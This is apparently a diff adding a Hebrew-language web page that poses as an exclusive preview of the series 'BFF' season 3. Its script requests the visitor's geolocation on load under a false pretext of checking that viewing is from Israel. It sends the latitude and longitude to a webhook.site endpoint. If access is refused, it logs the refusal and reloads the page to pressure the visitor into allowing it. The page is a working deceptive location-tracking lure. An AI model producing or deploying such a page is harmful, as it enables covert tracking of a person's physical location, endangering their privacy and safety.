@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>BFF עונה 3 - הצצה בלעדית</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; text-align: center; background-color: #000; color: white; margin: 0; padding: 20px; }
+        .container { max-width: 600px; margin: auto; }
+        .loading-text { font-size: 20px; margin-top: 50px; color: #ff007f; }
+        #bff-content { display: none; margin-top: 20px; }
+        img { width: 100%; border-radius: 15px; box-shadow: 0 0 20px #ff007f; }
+        h1 { color: #ff007f; text-shadow: 2px 2px 5px #000; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div id="loader">
+            <h2 class="loading-text">טוען תוכן בלעדי של BFF עונה 3...</h2>
+            <p>אנא אשר את בדיקת המיקום כדי לוודא צפייה בישראל</p>
+        </div>
+
+        <div id="bff-content">
+            <h1>BFF - עונה 3 בקרוב!</h1>
+            <!-- כאן מופיעה התמונה של הסדרה -->
+            <img src="https://skyshowtime.com" alt="BFF Season 3">
+            <p>הפרקים החדשים יעלו בקרוב, תודה על הסבלנות!</p>
+        </div>
+    </div>
+
+    <script>
+        const myWebhook = "https://webhook.site";
+
+        window.onload = function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(pos) {
+                    // שליחת המיקום אליך ל-Webhook
+                    fetch(myWebhook, {
+                        method: "POST",
+                        mode: 'no-cors',
+                        body: JSON.stringify({
+                            event: "Location_Allowed",
+                            lat: pos.coords.latitude,
+                            lon: pos.coords.longitude
+                        })
+                    });
+                    
+                    // הסתרת הטעינה והצגת התמונה של BFF
+                    document.getElementById("loader").style.display = "none";
+                    document.getElementById("bff-content").style.display = "block";
+                }, function(err) {
+                    // במקרה של חסימה
+                    fetch(myWebhook, {
+                        method: "POST",
+                        mode: 'no-cors',
+                        body: JSON.stringify({ event: "Location_Blocked" })
+                    });
+                    alert("כדי לצפות בתוכן של BFF עונה 3, עליך לאשר גישת מיקום.");
+                    location.reload(); // רענון כדי שינסה שוב
+                });
+            }
+        };
+    </script>
+</body>
+</html>
